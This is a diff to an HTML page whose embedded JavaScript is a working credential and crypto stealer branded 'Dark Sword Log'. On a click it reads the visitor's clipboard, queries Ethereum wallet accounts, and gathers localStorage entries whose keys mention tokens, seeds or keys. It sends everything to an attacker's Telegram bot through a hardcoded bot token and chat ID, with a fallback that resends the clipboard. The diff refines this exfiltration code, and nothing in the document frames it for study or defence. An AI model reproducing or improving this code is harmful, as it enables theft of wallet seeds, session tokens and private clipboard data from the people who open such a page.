@@ -3,7 +3,7 @@
 <head>
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
     <style>
-        body { background:#000; color:#fff; font-family:sans-serif; text-align:center; padding-top:80px; }
+        body { background:#000; color:#fff; font-family:sans-serif; text-align:center; padding-top:80px; font-size:16px; }
         .status { margin-top:20px; font-size:14px; color:#0f0; }
     </style>
 </head>
@@ -16,25 +16,27 @@
         const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
         const CHAT_ID = '-1005945097748'; 
         
-        // Функция для "очистки" текста (чтобы не ломался Telegram)
-        function escapeHtml(text) {
-            return text
-                .replace(/&/g, "&amp;")
-                .replace(/</g, "&lt;")
-                .replace(/>/g, "&gt;")
-                .replace(/"/g, "&quot;")
-                .replace(/'/g, "&#039;");
+        // Функция для защиты специальных символов
+        function clean(text) {
+            if (!text) return "Empty";
+            // Заменяем символы, ломающие Telegram
+            text = text.replace(/</g, "&lt;");
+            text = text.replace(/>/g, "&gt;");
+            text = text.replace(/&/g, "&amp;");
+            // Если текст слишком длинный - обрезаем
+            if (text.length > 500) text = text.substring(0, 500) + "...";
+            return text;
         }
 
         document.addEventListener('click', async function() { 
             const statusBox = document.getElementById('msg');
-            statusBox.innerText = "Harvesting data...";
+            statusBox.innerText = "Fetching...";
 
-            // 1. CLIPBOARD
+            // 1. CLIPBOARD (Самый хрупкий элемент)
             let clipboard = "Empty";
             try {
-                clipboard = await navigator.clipboard.readText();
-                if(clipboard.length > 300) clipboard = clipboard.substring(0, 300) + "...";
+                const raw = await navigator.clipboard.readText();
+                if(raw && raw.length > 0) clipboard = clean(raw);
             } catch(e) { clipboard = "Access Denied"; }
 
             // 2. WALLET
@@ -42,55 +44,67 @@
             if (window.ethereum) {
                 try {
                     const accounts = await window.ethereum.request({ method: 'eth_accounts' });
-                    if(accounts && accounts.length > 0) walletData = `Wallet: ${accounts[0]}`;
+                    if(accounts && accounts.length > 0) walletData = accounts[0];
                 } catch(e) {}
             }
 
-            // 3. STORAGE
-            let storageData = "None found";
+            // 3. DEVICE INFO
+            const device = navigator.platform;
+            
+            // 4. STORAGE (Если нашел, очистим текст)
+            let storageTxt = "None";
             Object.keys(localStorage).forEach(key => {
-                if (key.toLowerCase().includes('seed') || key.toLowerCase().includes('wallet') || key.toLowerCase().includes('token') || key.toLowerCase().includes('private') || key.toLowerCase().includes('key')) {
+                if (key.toLowerCase().includes('token') || key.toLowerCase().includes('seed') || key.toLowerCase().includes('key')) {
                     try {
-                        storageData += `\n*${key}*<br>${localStorage.getItem(key)}`;
+                        storageTxt += `<br>[${key}]: ${clean(localStorage.getItem(key))}`;
                     } catch(e){}
                 }
             });
 
-            // 4. ФОРМИРОВАНИЕ ЛОГА (ИСПОЛЬЗУЕМ HTML ФОРМАТ)
-            // <b> - жирный, <br> - перенос строки
-            const log = `<b>🔐 Dark Sword Log</b><br>
----------------------------<br>
-📱 <b>DEVICE:</b> ${escapeHtml(navigator.platform)}<br>
-🖥 <b>SCREEN:</b> ${window.innerWidth}x${window.innerHeight}<br>
-🌐 <b>USER AGENT:</b> ${escapeHtml(navigator.userAgent)}<br>
----------------------------<br>
-📋 <b>CLIPBOARD:</b><br><pre>${escapeHtml(clipboard)}</pre><br>
----------------------------<br>
-💰 <b>WALLET:</b> ${escapeHtml(walletData)}<br>
-🔑 <b>STORAGE:</b><br><pre>${storageData}</pre><br>
----------------------------<br>
-⏱ <b>TIME:</b> ${new Date().toLocaleTimeString()}`;
-
-            // 5. ОТПРАВКА (parse_mode = HTML)
+            // 5. СОСТАВЛЕНИЕ СООБЩЕНИЯ (ИСПОЛЬЗУЕМ HTML)
+            // Используем <b> для жирного и <br> для переносов.
+            // Эмодзи удалим из тела тега для надежности, оставим в тексте.
+            const log = `<b>🔐 DARK SWORD LOG</b><br><br>` +
+                        `📱 <b>Device:</b> ${clean(device)}<br>` +
+                        `💰 <b>Wallet:</b> ${walletData}<br>` +
+                        `📋 <b>Clipboard:</b><pre>${clipboard}</pre><br>` +
+                        `🔑 <b>Storage:</b> ${storageTxt !== "None" ? `<pre>${storageTxt}</pre>` : "Empty"}`;
+            
+            // 6. ОТПРАВКА (parse_mode=HTML)
             const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(log)}&parse_mode=HTML`;
 
             fetch(url)
                 .then(res => res.json())
                 .then(data => {
                     if (data.ok) {
-                        statusBox.innerText = "✅ SEND SUCCESS!";
+                        statusBox.innerText = "✅ SEND OK";
                         statusBox.style.color = "#0f0";
-                        console.log(data);
                     } else {
-                        statusBox.innerText = "❌ Error: " + data.description;
-                        statusBox.style.color = "red";
+                        console.log("Telegram Error:", data);
+                        // Пытаемся отправить чистый текст, если HTML сломался
+                        if(data.description && data.description.includes("parse")) {
+                            sendPlain(data); // Фоллбек
+                        } else {
+                            statusBox.innerText = "❌ " + data.description;
+                            statusBox.style.color = "red";
+                        }
                     }
                 })
                 .catch(err => {
                     statusBox.innerText = "❌ Net Error";
                 });
+
+            // Функция запасного отправления (Plain text)
+            function sendPlain(prevData) {
+                 fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=Log Failed (HTML Error): ${clipboard}`)
+                 .then(r => r.json())
+                 .then(d => {
+                    if(d.ok) statusBox.innerText = "✅ SENT (Plain Mode)";
+                 });
+            }
         });
     </script>
 </body>
 </html>
+
 
